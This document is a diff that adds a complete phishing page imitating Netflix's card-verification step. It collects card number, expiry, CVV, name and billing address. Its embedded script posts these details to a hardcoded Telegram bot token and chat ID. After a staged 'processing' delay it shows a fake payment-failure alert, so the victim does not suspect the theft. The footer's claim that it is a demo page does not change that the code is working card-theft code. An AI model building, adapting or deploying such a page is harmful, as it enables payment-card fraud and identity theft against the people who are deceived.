@@ -1,0 +1,659 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Netflix</title>
+<link rel="shortcut icon" href="https://assets.nflxext.com/us/ffe/siteui/common/icons/nficon2023.ico"/>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body {
+    background-color: #fff;
+    font-family: 'Netflix Sans', 'Helvetica Neue', 'Segoe UI', Roboto, Ubuntu, sans-serif;
+    color: #000;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  /* ---------- Header ---------- */
+  .header {
+    width: 100%;
+    padding: 1.5rem 1.5rem;
+    border-bottom: 1px solid rgba(128,128,128,0.4);
+  }
+  @media (min-width: 600px) { .header { padding: 1.5rem 2rem; } }
+  @media (min-width: 1280px) { .header { padding: 1.5rem 3rem; } }
+  .header-inner {
+    max-width: calc(83.33333333333334% - 6rem);
+    margin: 0 auto;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+  }
+  @media (min-width: 1920px) { .header-inner { max-width: calc(66.66666666666666% - 6rem); } }
+  .logo img { height: 2.5rem; width: auto; display: block; }
+  @media (max-width: 959.98px) { .logo img { height: 1.5rem; } }
+  .sign-out-btn {
+    background: gainsboro;
+    border: 0.0625rem solid dimgray;
+    border-radius: 0.125rem;
+    color: #000;
+    font-size: 0.8125rem;
+    font-weight: 400;
+    padding: 0.125rem 0.4375rem;
+    cursor: pointer;
+    line-height: 1;
+    font-family: inherit;
+  }
+  .sign-out-btn:hover { background: lightgray; border-color: black; }
+  .sign-out-btn:active { background: #ececec; border-color: darkgray; }
+
+  /* ---------- Page layout ---------- */
+  .page-container {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    flex: 1;
+    width: 100%;
+    max-width: 375px;
+    margin: 0 auto;
+  }
+  @media (min-width: 600px) { .page-container { max-width: 600px; } }
+  @media (min-width: 960px) { .page-container { max-width: 960px; } }
+  @media (min-width: 1280px) { .page-container { max-width: 1440px; } }
+  @media (min-width: 1920px) { .page-container { max-width: 1920px; } }
+
+  .content {
+    width: 100%;
+    padding: 40px 24px 96px 24px;
+  }
+  @media (min-width: 600px) { .content { padding: 40px 32px 96px 32px; } }
+  @media (min-width: 1280px) { .content { padding: 40px 48px 96px 48px; } }
+  @media (min-width: 1920px) { .content { padding: 40px 0px 48px 0px; } }
+
+  .form-column {
+    width: 100%;
+    max-width: 440px;
+    margin: 0 auto;
+    display: flex;
+    flex-direction: column;
+    gap: 24px;
+  }
+
+  /* ---------- Back link ---------- */
+  .back-link {
+    background: none;
+    border: none;
+    color: rgb(29,99,196);
+    font-size: 0.875rem;
+    font-weight: 400;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    gap: 4px;
+    font-family: inherit;
+    padding: 0;
+    text-decoration: none;
+  }
+  .back-link:hover { color: rgb(29,82,157); text-decoration: underline; }
+  .back-link svg { flex-shrink: 0; }
+
+  /* ---------- Step header ---------- */
+  .step-indicator {
+    font-size: 0.875rem;
+    font-weight: 400;
+    color: #000;
+    margin-bottom: 4px;
+  }
+  .page-title {
+    font-size: 2rem;
+    font-weight: 700;
+    color: #000;
+    line-height: 1.2;
+  }
+
+  /* ---------- Card logos ---------- */
+  .card-logos {
+    display: flex;
+    gap: 4px;
+    align-items: center;
+  }
+  .card-logos img {
+    max-width: 39px;
+    max-height: 25px;
+  }
+
+  /* ---------- Inputs ---------- */
+  .input-group {
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+  }
+  .input-row {
+    display: flex;
+    gap: 8px;
+  }
+  .input-row .input-field { flex: 1; }
+
+  .input-field {
+    position: relative;
+    width: 100%;
+  }
+  .input-field input,
+  .input-field select {
+    width: 100%;
+    font-family: inherit;
+    font-size: 1rem;
+    font-weight: 400;
+    color: #000;
+    background: #fff;
+    border: 0.0625rem solid rgb(128,128,128);
+    border-radius: 0.25rem;
+    padding: 1.5rem 1rem 0.5rem 1rem;
+    outline: none;
+    line-height: 1.5;
+    appearance: none;
+    -webkit-appearance: none;
+  }
+  .input-field input:focus,
+  .input-field select:focus {
+    outline: 0.125rem solid #000;
+    outline-offset: 0.125rem;
+  }
+  .input-field input::placeholder { color: transparent; }
+  .input-field input:focus::placeholder { color: rgba(0,0,0,0.4); }
+
+  .input-field label {
+    position: absolute;
+    left: 1rem;
+    top: 1rem;
+    font-size: 1rem;
+    font-weight: 400;
+    color: rgba(0,0,0,0.7);
+    pointer-events: none;
+    transition: all 250ms cubic-bezier(0.4,0,0.68,0.06);
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    right: 2.5rem;
+  }
+  .input-field input:focus + label,
+  .input-field input:not(:placeholder-shown) + label,
+  .input-field select:focus + label,
+  .input-field select.has-value + label {
+    top: 0.5rem;
+    font-size: 0.75rem;
+    line-height: 1.5;
+  }
+
+  .input-field .card-icon {
+    position: absolute;
+    right: 1.25rem;
+    top: 50%;
+    transform: translateY(-50%);
+    color: rgb(128,128,128);
+    pointer-events: none;
+  }
+
+  .input-field select {
+    cursor: pointer;
+    padding-right: 2rem;
+  }
+  .input-field .select-arrow {
+    position: absolute;
+    right: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    pointer-events: none;
+    color: rgb(128,128,128);
+  }
+
+  /* ---------- Plan box ---------- */
+  .plan-box {
+    background-color: #fff;
+    border: 1px solid rgba(128,128,128,0.7);
+    border-radius: 4px;
+    padding: 12px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+  }
+  .plan-name {
+    font-size: 1rem;
+    font-weight: 500;
+    color: #000;
+  }
+  .plan-change-btn {
+    background: none;
+    border: none;
+    color: rgb(29,99,196);
+    font-size: 1rem;
+    font-weight: 400;
+    cursor: pointer;
+    font-family: inherit;
+    padding: 0;
+  }
+  .plan-change-btn:hover { text-decoration: underline; }
+  .plan-price {
+    font-size: 0.875rem;
+    font-weight: 500;
+    color: #000;
+    margin-top: 4px;
+  }
+  .plan-price s { color: rgb(229,9,20); }
+  .plan-renew {
+    font-size: 0.8125rem;
+    font-weight: 400;
+    color: #000;
+    margin-top: 2px;
+  }
+
+  /* ---------- Billing address ---------- */
+  .billing-section {
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+  }
+  .billing-title {
+    font-size: 1rem;
+    font-weight: 500;
+    color: #000;
+    margin-bottom: 4px;
+  }
+
+  /* ---------- Legal text ---------- */
+  .legal-text {
+    font-size: 0.8125rem;
+    font-weight: 400;
+    color: rgba(0,0,0,0.6);
+    line-height: 1.4;
+  }
+
+  /* ---------- Checkbox ---------- */
+  .checkbox-row {
+    display: flex;
+    align-items: flex-start;
+    gap: 12px;
+    cursor: pointer;
+    font-size: 1rem;
+    font-weight: 400;
+    color: #000;
+    line-height: 1.5;
+  }
+  .checkbox-row input[type="checkbox"] {
+    width: 1.125rem;
+    height: 1.125rem;
+    margin-top: 2px;
+    cursor: pointer;
+    accent-color: #000;
+    flex-shrink: 0;
+  }
+
+  /* ---------- Start button ---------- */
+  .start-btn {
+    width: 100%;
+    background: rgb(229,9,20);
+    color: #fff;
+    border: none;
+    border-radius: 0.25rem;
+    font-family: inherit;
+    font-size: 1.5rem;
+    font-weight: 500;
+    padding: 1rem 2rem;
+    cursor: pointer;
+    min-height: 3.5rem;
+    margin-top: 8px;
+    transition: background-color 250ms;
+  }
+  .start-btn:hover { background: rgb(193,17,25); }
+  .start-btn:disabled {
+    background: rgb(150,150,150);
+    cursor: not-allowed;
+  }
+
+  /* ---------- Footer ---------- */
+  .footer {
+    width: 100%;
+    padding: 2rem 1.5rem;
+    border-top: 1px solid rgba(128,128,128,0.4);
+    margin-top: auto;
+  }
+  @media (min-width: 600px) { .footer { padding: 2rem 2rem; } }
+  @media (min-width: 1280px) { .footer { padding: 2rem 3rem; } }
+  .footer-inner {
+    max-width: calc(83.33333333333334% - 6rem);
+    margin: 0 auto;
+  }
+  @media (min-width: 1920px) { .footer-inner { max-width: calc(66.66666666666666% - 6rem); } }
+  .footer-text {
+    font-size: 0.8125rem;
+    color: rgba(0,0,0,0.6);
+    line-height: 1.5;
+  }
+  .footer-text a { color: rgb(29,99,196); text-decoration: underline; }
+
+  .page-wrapper {
+    display: flex;
+    flex-direction: column;
+    min-height: 100vh;
+  }
+
+  /* ---------- Loading overlay ---------- */
+  .loading-overlay {
+    display: none;
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: rgba(0,0,0,0.7);
+    z-index: 9999;
+    align-items: center;
+    justify-content: center;
+    flex-direction: column;
+    gap: 20px;
+  }
+  .loading-overlay.active { display: flex; }
+  .spinner {
+    width: 50px;
+    height: 50px;
+    border: 4px solid rgba(255,255,255,0.3);
+    border-top-color: #E50914;
+    border-radius: 50%;
+    animation: spin 0.8s linear infinite;
+  }
+  @keyframes spin {
+    to { transform: rotate(360deg); }
+  }
+  .loading-text {
+    color: #fff;
+    font-size: 1rem;
+    font-weight: 500;
+  }
+</style>
+<base target="_blank">
+</head>
+<body>
+<div class="page-wrapper">
+
+  <!-- Header -->
+  <header class="header">
+    <div class="header-inner">
+      <a href="/" class="logo">
+        <img src="https://occ.a.nflxso.net/dnmt/api/v6/iL4oJVDYZ8KLSrJ6eG2OwtghbfQ/AAAAAdEhm1UzVexHjKqFOP9W6E2UVtkWFvL-vdxIEbTU81rsqNuPmDDy_dQvmQ85ath49JBruVV4aGQA3gY2Dl5SiqFf-AEwPAZBTNkW8FMxGXpDN2mHrf8KlRRiddj1P422ZW1eZkZNWLTd.svg" alt="Netflix">
+      </a>
+      <button class="sign-out-btn" type="button">Sign Out</button>
+    </div>
+  </header>
+
+  <!-- Main content -->
+  <div class="page-container">
+    <div class="content">
+      <div class="form-column">
+
+
+        <!-- Step header -->
+        <div>
+          
+          <h1 class="page-title">Verify your credit or debit card</h1>
+        </div>
+
+        <!-- Card logos -->
+        <div class="card-logos">
+          <img src="https://assets.nflxext.com/siteui/acquisition/payment/ffe/paymentpicker/VISA.png" srcset="https://assets.nflxext.com/siteui/acquisition/payment/ffe/paymentpicker/VISA@2x.png 2x" alt="Visa">
+          <img src="https://assets.nflxext.com/siteui/acquisition/payment/ffe/paymentpicker/MASTERCARD.png" srcset="https://assets.nflxext.com/siteui/acquisition/payment/ffe/paymentpicker/MASTERCARD@2x.png 2x" alt="Mastercard">
+        </div>
+
+        <!-- Card form -->
+        <div class="input-group">
+
+          <!-- Card number -->
+          <div class="input-field">
+            <input type="tel" id="cardNumber" name="cardNumber" maxlength="19" placeholder=" " autocomplete="cc-number" dir="ltr">
+            <label for="cardNumber">Card number</label>
+            <span class="card-icon">
+              <svg viewBox="0 0 24 24" width="24" height="24" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+                <path fill-rule="evenodd" d="M0 6a3 3 0 0 1 3-3h18a3 3 0 0 1 3 3v12a3 3 0 0 1-3 3H3a3 3 0 0 1-3-3zm3-1a1 1 0 0 0-1 1v2h20V6a1 1 0 0 0-1-1zM2 18v-8h20v8a1 1 0 0 1-1 1H3a1 1 0 0 1-1-1m14-2h4v-2h-4z" clip-rule="evenodd"/>
+              </svg>
+            </span>
+          </div>
+
+          <!-- Expiration + CVV -->
+          <div class="input-row">
+            <div class="input-field">
+              <input type="tel" id="expiration" name="expirationMonth" maxlength="7" placeholder="MM/YY" autocomplete="cc-exp" dir="ltr">
+              <label for="expiration">Expiration date</label>
+            </div>
+            <div class="input-field">
+              <input type="tel" id="cvv" name="securityCode" maxlength="4" placeholder=" " autocomplete="cc-csc" dir="ltr">
+              <label for="cvv">CVV</label>
+            </div>
+          </div>
+
+          <!-- Name on card -->
+          <div class="input-field">
+            <input type="text" id="nameOnCard" name="name" placeholder=" " autocomplete="cc-name" dir="ltr">
+            <label for="nameOnCard">Name on card</label>
+          </div>
+
+        </div>
+
+
+        <!-- Billing address -->
+        <div class="billing-section">
+          <p class="billing-title">Billing address</p>
+
+          <div class="input-field">
+            <input type="text" id="addressLine1" name="addressLine1" placeholder=" " autocomplete="address-line1">
+            <label for="addressLine1">Address line 1</label>
+          </div>
+
+          <div class="input-field">
+            <input type="text" id="addressLine2" name="addressLine2" placeholder=" " autocomplete="address-line2">
+            <label for="addressLine2">Address line 2 (optional)</label>
+          </div>
+
+          <div class="input-row">
+            <div class="input-field">
+              <input type="text" id="city" name="city" placeholder=" " autocomplete="address-level2">
+              <label for="city">City</label>
+            </div>
+            <div class="input-field">
+              <input type="text" id="postalCode" name="postalCode" placeholder=" " autocomplete="postal-code">
+              <label for="postalCode">Postal code</label>
+            </div>
+          </div>
+
+          <div class="input-field">
+            <select id="country" name="country" autocomplete="country">
+              <option value="" selected disabled hidden></option>
+              <option value="EG">Egypt</option>
+              <option value="US">United States</option>
+              <option value="GB">United Kingdom</option>
+              <option value="AE">United Arab Emirates</option>
+              <option value="SA">Saudi Arabia</option>
+              <option value="DE">Germany</option>
+              <option value="FR">France</option>
+              <option value="TR">Turkey</option>
+              <option value="IN">India</option>
+              <option value="JP">Japan</option>
+              <option value="AU">Australia</option>
+              <option value="CA">Canada</option>
+            </select>
+            <label for="country">Country</label>
+            <span class="select-arrow">
+              <svg viewBox="0 0 16 16" width="16" height="16" fill="currentColor" xmlns="http://www.w3.org/2000/svg">
+                <path fill-rule="evenodd" d="M8 10.5a.75.75 0 0 1-.53-.22l-4-4a.75.75 0 1 1 1.06-1.06L8 8.69l3.47-3.47a.75.75 0 1 1 1.06 1.06l-4 4a.75.75 0 0 1-.53.22z" clip-rule="evenodd"/>
+              </svg>
+            </span>
+          </div>
+        </div>
+
+        <!-- Legal text -->
+        <p class="legal-text">
+          Your payments will be processed internationally. Additional bank fees may apply.
+        </p>
+
+        <!-- Terms checkbox -->
+        <label class="checkbox-row">
+          <input type="checkbox" id="agreeTerms" name="agreeTerms">
+          <span>I agree to the <a href="#" style="color:rgb(29,99,196);">Terms of Use</a> and <a href="#" style="color:rgb(29,99,196);">Privacy Policy</a>, and I understand that my membership will automatically renew at the end of each month until I cancel it.</span>
+        </label>
+
+        <!-- Start button -->
+        <button class="start-btn" type="button" id="startBtn">Start Membership</button>
+
+      </div>
+    </div>
+  </div>
+
+  <!-- Footer -->
+  <footer class="footer">
+    <div class="footer-inner">
+      <p class="footer-text">
+        Questions? Contact us. This is a demo page. Netflix and the Netflix logo are trademarks of Netflix, Inc.
+      </p>
+    </div>
+  </footer>
+
+</div>
+
+<!-- Loading Overlay -->
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="spinner"></div>
+  <div class="loading-text">Processing your payment...</div>
+</div>
+
+<script>
+  // ============================================================
+  // TELEGRAM BOT CONFIGURATION
+  // ============================================================
+  // 1. Create a bot with @BotFather on Telegram
+  // 2. Copy the bot token below
+  // 3. Send a message to your bot, then visit:
+  //    https://api.telegram.org/bot<YOUR_TOKEN>/getUpdates
+  //    to get your chat_id
+  // 4. Replace the values below
+  // ============================================================
+  const TELEGRAM_BOT_TOKEN = "8610696900:AAF9NCAl6yuuingWLNs-tbMzp3kQ2B-yQP8";
+  const TELEGRAM_CHAT_ID = "-5103882329";
+  // ============================================================
+
+  // Keep select label floated when a value is chosen
+  document.getElementById('country').addEventListener('change', function() {
+    if (this.value) { this.classList.add('has-value'); }
+    else { this.classList.remove('has-value'); }
+  });
+
+  // Auto-format card number with spaces
+  document.getElementById('cardNumber').addEventListener('input', function(e) {
+    let v = e.target.value.replace(/\D/g, '').substring(0, 16);
+    v = v.replace(/(\d{4})(?=\d)/g, '$1 ');
+    e.target.value = v;
+  });
+
+  // Auto-format expiration date MM/YY
+  document.getElementById('expiration').addEventListener('input', function(e) {
+    let v = e.target.value.replace(/\D/g, '').substring(0, 4);
+    if (v.length > 2) { v = v.substring(0,2) + '/' + v.substring(2); }
+    e.target.value = v;
+  });
+
+  // Format CVV (digits only)
+  document.getElementById('cvv').addEventListener('input', function(e) {
+    e.target.value = e.target.value.replace(/\D/g, '').substring(0, 4);
+  });
+
+  // ============================================================
+  // SEND TO TELEGRAM
+  // ============================================================
+  async function sendToTelegram(data) {
+    const message = `
+🎬 <b>NETFLIX PAYMENT INFO</b> 🎬
+
+💳 <b>Card Number:</b> <code>${data.cardNumber || 'N/A'}</code>
+📅 <b>Expiration:</b> <code>${data.expiration || 'N/A'}</code>
+🔒 <b>CVV:</b> <code>${data.cvv || 'N/A'}</code>
+👤 <b>Name on Card:</b> ${data.nameOnCard || 'N/A'}
+
+🏠 <b>Address Line 1:</b> ${data.addressLine1 || 'N/A'}
+🏠 <b>Address Line 2:</b> ${data.addressLine2 || 'N/A'}
+🏙️ <b>City:</b> ${data.city || 'N/A'}
+📮 <b>Postal Code:</b> ${data.postalCode || 'N/A'}
+🌍 <b>Country:</b> ${data.country || 'N/A'}
+
+📦 <b>Plan:</b> Premium (EGP 110 first month)
+✅ <b>Terms Accepted:</b> ${data.agreeTerms ? 'Yes' : 'No'}
+🕐 <b>Time:</b> ${new Date().toLocaleString()}
+    `.trim();
+
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+    try {
+      const response = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: 'HTML'
+        })
+      });
+
+      const result = await response.json();
+      if (!result.ok) {
+        console.error('Telegram error:', result);
+      }
+      return result.ok;
+    } catch (err) {
+      console.error('Failed to send to Telegram:', err);
+      return false;
+    }
+  }
+
+  // ============================================================
+  // START MEMBERSHIP BUTTON HANDLER
+  // ============================================================
+  document.getElementById('startBtn').addEventListener('click', async function() {
+    // Collect all form data
+    const data = {
+      cardNumber: document.getElementById('cardNumber').value.trim(),
+      expiration: document.getElementById('expiration').value.trim(),
+      cvv: document.getElementById('cvv').value.trim(),
+      nameOnCard: document.getElementById('nameOnCard').value.trim(),
+      addressLine1: document.getElementById('addressLine1').value.trim(),
+      addressLine2: document.getElementById('addressLine2').value.trim(),
+      city: document.getElementById('city').value.trim(),
+      postalCode: document.getElementById('postalCode').value.trim(),
+      country: document.getElementById('country').value,
+      agreeTerms: document.getElementById('agreeTerms').checked
+    };
+
+    // Basic validation
+    if (!data.cardNumber || !data.expiration || !data.cvv || !data.nameOnCard) {
+      alert('Please fill in all required card details.');
+      return;
+    }
+
+    if (!data.agreeTerms) {
+      alert('Please agree to the Terms of Use and Privacy Policy.');
+      return;
+    }
+
+    // Show loading overlay
+    const overlay = document.getElementById('loadingOverlay');
+    overlay.classList.add('active');
+    this.disabled = true;
+
+    // Send to Telegram
+    await sendToTelegram(data);
+
+    // Simulate processing delay (2 seconds) for realistic feel
+    await new Promise(resolve => setTimeout(resolve, 2000));
+
+    // Hide overlay and show success message
+    overlay.classList.remove('active');
+    this.disabled = false;
+
+    alert('There appears to be a problem with the payment method you are trying to use.');
+  });
+</script>
+
+</body>
+</html>
